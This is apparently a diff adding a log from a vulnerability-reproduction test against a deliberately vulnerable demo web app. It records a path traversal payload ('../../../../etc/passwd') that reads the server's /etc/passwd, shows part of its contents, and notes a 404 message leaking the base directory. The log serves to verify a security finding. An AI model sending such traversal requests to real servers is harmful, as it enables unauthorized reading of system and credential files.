@@ -1,0 +1,18 @@
+$ go -C ./work/repro-1 test -count=1 ./findings/fnd_269dca93/...
+ok  	exocomp-repro/findings/fnd_269dca93	0.005s
+exit code: 0
+
+Verbose run assertion line:
+  fnd_269dca93 REPRODUCED: /download?file=../../../../etc/passwd returned 839 bytes of the server's /etc/passwd
+
+Observed:
+  GET /download?file=welcome.txt                -> 200, application/octet-stream, 48 bytes
+                                                   "Welcome to the exocomp-demos vulnerable webapp.\n"
+  GET /download?file=../../../../etc/passwd     -> 200, application/octet-stream, 839 bytes
+                                                   "root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:...nobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin\n"
+  GET /download?file=exocomp-does-not-exist.txt -> 404, 117 bytes
+                                                   "Cannot read exocomp-does-not-exist.txt: [Errno 2] No such file or directory: '/app/files/exocomp-does-not-exist.txt'"
+
+The 404 control proves the handler genuinely resolves paths on disk (base dir /app/files),
+so the 200 result for the traversal payload is a real arbitrary file read, not a canned response.
+Note: the 404 body additionally discloses the absolute base directory /app/files.
